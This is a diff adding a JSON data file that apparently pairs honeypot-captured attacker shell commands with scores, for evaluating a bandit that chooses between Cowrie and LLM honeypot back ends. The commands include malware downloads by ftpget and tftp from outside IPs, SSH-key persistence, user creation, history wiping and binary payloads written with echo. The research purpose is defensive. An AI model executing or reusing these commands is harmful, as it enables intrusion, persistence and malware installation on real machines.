@@ -1,0 +1,457 @@
+{
+ "formula": "psi_n = mean over existing arms k of BCE(p_kn, y_kn)   (LLM Bandit Eq. 7)",
+ "existing_arms": [
+  "cowrie",
+  "on_device",
+  "cloud"
+ ],
+ "n_strata": 5,
+ "pool": "1780 commands from training sessions",
+ "fit_prompts": [
+  {
+   "session_id": "27765",
+   "position_in_session": 17,
+   "cmd": "/bin/busybox echo -e '\\x47\\x72\\x6f\\x70/proc' > /proc/.nippon",
+   "psi": 1.1322,
+   "stratum": 5
+  },
+  {
+   "session_id": "27765",
+   "position_in_session": 70,
+   "cmd": "/bin/busybox rm -f /dev/mqueue/.nippon",
+   "psi": 0.3795,
+   "stratum": 3
+  },
+  {
+   "session_id": "27765",
+   "position_in_session": 101,
+   "cmd": "/bin/busybox echo -e '\\x47\\x72\\x6f\\x70/proc/kcore' > /proc/kcore/.nippon",
+   "psi": 1.1341,
+   "stratum": 5
+  },
+  {
+   "session_id": "6028",
+   "position_in_session": 50,
+   "cmd": "/gisdfoewrsfdf",
+   "psi": 0.2452,
+   "stratum": 1
+  },
+  {
+   "session_id": "6028",
+   "position_in_session": 57,
+   "cmd": "nan",
+   "psi": 0.0946,
+   "stratum": 1
+  },
+  {
+   "session_id": "223963",
+   "position_in_session": 19,
+   "cmd": "\"background\": false,",
+   "psi": 0.7189,
+   "stratum": 5
+  },
+  {
+   "session_id": "223963",
+   "position_in_session": 25,
+   "cmd": "\"rdmsr\": true,",
+   "psi": 0.525,
+   "stratum": 4
+  },
+  {
+   "session_id": "223963",
+   "position_in_session": 83,
+   "cmd": "\"user-agent\": null,",
+   "psi": 0.4874,
+   "stratum": 4
+  },
+  {
+   "session_id": "166027",
+   "position_in_session": 26,
+   "cmd": "chmod 700 ~/.ssh",
+   "psi": 0.2821,
+   "stratum": 2
+  },
+  {
+   "session_id": "223618",
+   "position_in_session": 2,
+   "cmd": "perl udp.pl",
+   "psi": 0.2281,
+   "stratum": 1
+  },
+  {
+   "session_id": "99499",
+   "position_in_session": 14,
+   "cmd": "ls -a",
+   "psi": 0.4774,
+   "stratum": 3
+  },
+  {
+   "session_id": "99499",
+   "position_in_session": 36,
+   "cmd": "chmod +x *",
+   "psi": 0.9556,
+   "stratum": 5
+  },
+  {
+   "session_id": "223720",
+   "position_in_session": 35,
+   "cmd": "perl n 200",
+   "psi": 0.3661,
+   "stratum": 3
+  },
+  {
+   "session_id": "187830",
+   "position_in_session": 5,
+   "cmd": "mv ssh1.txt lynx.txt",
+   "psi": 0.9863,
+   "stratum": 5
+  },
+  {
+   "session_id": "229990",
+   "position_in_session": 31,
+   "cmd": "uptime",
+   "psi": 0.508,
+   "stratum": 4
+  },
+  {
+   "session_id": "2723",
+   "position_in_session": 2,
+   "cmd": "sh ssh.sh",
+   "psi": 0.2054,
+   "stratum": 1
+  },
+  {
+   "session_id": "11867",
+   "position_in_session": 5,
+   "cmd": "chmod 777 loligang.mips",
+   "psi": 0.2561,
+   "stratum": 1
+  },
+  {
+   "session_id": "27661",
+   "position_in_session": 19,
+   "cmd": "LC_ALL=C grep \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDTiGm9b44ZjkQoMkcGuVsC8SGW7a9aFODS6nb64WnMwBwKPja7k56LyBBdVRm+MeKecx6Q/qLn5J+ggJ6um/LoCjKJLrX2dFOjGdyR4ZjnVBwibgr8PLrPoo7bUkaR3DMjfhcmoRlFrj51aN6g0TYHejCmug3TRpg37djYKqJ539iGNcmj021ZlzDBrjfIxUY849O72GsMuytk8n3K6XFxHj8gHyOsB7NgyvE39x9/SoGq2gkQS6TFun6dhmsr+ORokfS2265RwbdEOfnwL2LnQNuhiePlOUHRqzpc0K2pu9TGo1vNRIGSymCatMUNgnNX3tfcuMP5e8f1xDVh7fx3\" ~/.ssh/authorized_keys",
+   "psi": 0.9126,
+   "stratum": 5
+  },
+  {
+   "session_id": "91718",
+   "position_in_session": 10,
+   "cmd": "sh kjUiwa2.sh",
+   "psi": 0.2793,
+   "stratum": 1
+  },
+  {
+   "session_id": "91718",
+   "position_in_session": 12,
+   "cmd": "ftpget -v -u anonymous -p anonymous -P 21 151.80.197.109 kjUiwa2.sh kjUiwa2.sh",
+   "psi": 0.5619,
+   "stratum": 4
+  },
+  {
+   "session_id": "198341",
+   "position_in_session": 18,
+   "cmd": "^C",
+   "psi": 0.3012,
+   "stratum": 2
+  },
+  {
+   "session_id": "223948",
+   "position_in_session": 24,
+   "cmd": "perl bot.plls",
+   "psi": 0.3858,
+   "stratum": 3
+  },
+  {
+   "session_id": "26748",
+   "position_in_session": 8,
+   "cmd": "sh sensi2.sh",
+   "psi": 0.3084,
+   "stratum": 2
+  },
+  {
+   "session_id": "29521",
+   "position_in_session": 6,
+   "cmd": "chmod 777 zatoempire.sh",
+   "psi": 0.2843,
+   "stratum": 2
+  },
+  {
+   "session_id": "225864",
+   "position_in_session": 23,
+   "cmd": "xz",
+   "psi": 0.9086,
+   "stratum": 5
+  },
+  {
+   "session_id": "11200",
+   "position_in_session": 1,
+   "cmd": "cd test",
+   "psi": 0.52,
+   "stratum": 4
+  },
+  {
+   "session_id": "64668",
+   "position_in_session": 5,
+   "cmd": "admin@123",
+   "psi": 0.216,
+   "stratum": 1
+  },
+  {
+   "session_id": "208989",
+   "position_in_session": 17,
+   "cmd": "admin 7ujMko0admin\u0018y\\",
+   "psi": 1.0352,
+   "stratum": 5
+  },
+  {
+   "session_id": "208989",
+   "position_in_session": 25,
+   "cmd": "ls",
+   "psi": 0.4857,
+   "stratum": 3
+  },
+  {
+   "session_id": "13694",
+   "position_in_session": 1,
+   "cmd": "nohup /root/svip8 > /dev/null 2>&1 &",
+   "psi": 0.3042,
+   "stratum": 2
+  },
+  {
+   "session_id": "74769",
+   "position_in_session": 9,
+   "cmd": "chmod u+x syn2023",
+   "psi": 0.2139,
+   "stratum": 1
+  },
+  {
+   "session_id": "15241",
+   "position_in_session": 0,
+   "cmd": "wdir=\"/bin\"",
+   "psi": 0.3957,
+   "stratum": 3
+  },
+  {
+   "session_id": "59632",
+   "position_in_session": 2,
+   "cmd": "sh zyxnlbins.sh",
+   "psi": 0.5247,
+   "stratum": 4
+  },
+  {
+   "session_id": "16067",
+   "position_in_session": 38,
+   "cmd": ">aIRGuiCx09",
+   "psi": 0.4933,
+   "stratum": 4
+  },
+  {
+   "session_id": "30101",
+   "position_in_session": 3,
+   "cmd": "export HISTFILE=/dev/null",
+   "psi": 0.2304,
+   "stratum": 1
+  },
+  {
+   "session_id": "30101",
+   "position_in_session": 6,
+   "cmd": "cd",
+   "psi": 0.2823,
+   "stratum": 2
+  },
+  {
+   "session_id": "74149",
+   "position_in_session": 9,
+   "cmd": ">/var/t && cd /var/ && >retrieve",
+   "psi": 0.4293,
+   "stratum": 3
+  },
+  {
+   "session_id": "198354",
+   "position_in_session": 6,
+   "cmd": "cd ..",
+   "psi": 0.333,
+   "stratum": 2
+  },
+  {
+   "session_id": "216499",
+   "position_in_session": 8,
+   "cmd": "sh backuper2.sh",
+   "psi": 0.9546,
+   "stratum": 5
+  },
+  {
+   "session_id": "5611",
+   "position_in_session": 11,
+   "cmd": "/bin/busybox cat /proc/cpuinfo",
+   "psi": 0.3587,
+   "stratum": 2
+  },
+  {
+   "session_id": "10731",
+   "position_in_session": 1,
+   "cmd": "chmod 777 dvrh31337",
+   "psi": 0.4472,
+   "stratum": 3
+  },
+  {
+   "session_id": "12580",
+   "position_in_session": 21,
+   "cmd": "cd /tmp",
+   "psi": 0.4031,
+   "stratum": 3
+  },
+  {
+   "session_id": "12580",
+   "position_in_session": 58,
+   "cmd": "/bin/busybox chmod 777 jeSjax",
+   "psi": 0.4478,
+   "stratum": 3
+  },
+  {
+   "session_id": "12580",
+   "position_in_session": 127,
+   "cmd": "sh /tmp/jeSjax",
+   "psi": 0.1804,
+   "stratum": 1
+  },
+  {
+   "session_id": "16069",
+   "position_in_session": 8,
+   "cmd": "/bin/busybox rm -rf .file aIRGuiCx09 .m",
+   "psi": 0.3626,
+   "stratum": 2
+  },
+  {
+   "session_id": "16069",
+   "position_in_session": 25,
+   "cmd": ">/boot/.file && cd /boot/",
+   "psi": 0.3593,
+   "stratum": 2
+  },
+  {
+   "session_id": "22437",
+   "position_in_session": 10,
+   "cmd": "pam-auth-update",
+   "psi": 1.3645,
+   "stratum": 5
+  },
+  {
+   "session_id": "29695",
+   "position_in_session": 6,
+   "cmd": "tftp 45.129.2.127 -c get UwUsh",
+   "psi": 0.5847,
+   "stratum": 4
+  },
+  {
+   "session_id": "29695",
+   "position_in_session": 7,
+   "cmd": "tftp -r UwUsh -g 45.129.2.127",
+   "psi": 0.5693,
+   "stratum": 4
+  },
+  {
+   "session_id": "216434",
+   "position_in_session": 0,
+   "cmd": "useradd -M -p 12EXJHz3EvLIo -s /bin/bash x4_nb",
+   "psi": 0.6554,
+   "stratum": 4
+  }
+ ],
+ "check_prompts": [
+  {
+   "session_id": "27765",
+   "position_in_session": 8,
+   "cmd": "/bin/busybox echo -e '\\x47\\x72\\x6f\\x70/tmp' > /tmp/.nippon",
+   "psi": 0.4649,
+   "stratum": 3
+  },
+  {
+   "session_id": "27765",
+   "position_in_session": 59,
+   "cmd": "/bin/busybox echo -e '\\x47\\x72\\x6f\\x70/sys/fs/cgroup/devices' > /sys/fs/cgroup/devices/.nippon",
+   "psi": 1.0951,
+   "stratum": 5
+  },
+  {
+   "session_id": "6028",
+   "position_in_session": 88,
+   "cmd": "echo -ne '\\x41\\x02\\x00\\x00\\xff\\x01\\x00\\x00\\x68\\x83\\x00\\x00\\x70\\x83\\x00\\x00\\x78\\x83\\x00\\x00\\x0a\\x0d\\x0a\\x0d\\x9c\\x83\\x00\\x00\\x95\\xff\\xff\\xea\\x70\\x40\\x2d\\xe9\\x10\\x40\\x8d\\xe2\\x70\\x00\\x94\\xe8\\x71\\x00\\x90\\xef\\x01\\x0a\\x70\\xe3\\x00\\x40\\xa0\\xe1\\x70\\x80\\xbd\\x98\\x03\\x00\\x00\\xeb' >> usb_ver",
+   "psi": 0.3366,
+   "stratum": 2
+  },
+  {
+   "session_id": "223618",
+   "position_in_session": 10,
+   "cmd": "perl paul",
+   "psi": 0.3323,
+   "stratum": 2
+  },
+  {
+   "session_id": "223618",
+   "position_in_session": 25,
+   "cmd": "^C",
+   "psi": 0.9117,
+   "stratum": 5
+  },
+  {
+   "session_id": "198347",
+   "position_in_session": 25,
+   "cmd": "tar -xzvf pss",
+   "psi": 0.5958,
+   "stratum": 4
+  },
+  {
+   "session_id": "80845",
+   "position_in_session": 5,
+   "cmd": "ls",
+   "psi": 0.4857,
+   "stratum": 3
+  },
+  {
+   "session_id": "84072",
+   "position_in_session": 0,
+   "cmd": "cd /tmp",
+   "psi": 0.1992,
+   "stratum": 1
+  },
+  {
+   "session_id": "15241",
+   "position_in_session": 9,
+   "cmd": "mv /bin/wget /bin/good",
+   "psi": 0.5205,
+   "stratum": 4
+  },
+  {
+   "session_id": "12580",
+   "position_in_session": 47,
+   "cmd": "sh /tmp/jeSjax",
+   "psi": 0.1804,
+   "stratum": 1
+  }
+ ],
+ "heldout_session_ids": [
+  "11381",
+  "11652",
+  "11952",
+  "12040",
+  "133328",
+  "158324",
+  "16334",
+  "17865",
+  "191396",
+  "200900",
+  "208994",
+  "2578",
+  "28825",
+  "42885",
+  "568",
+  "6559",
+  "67123",
+  "709",
+  "7419",
+  "8462",
+  "91614"
+ ]
+}
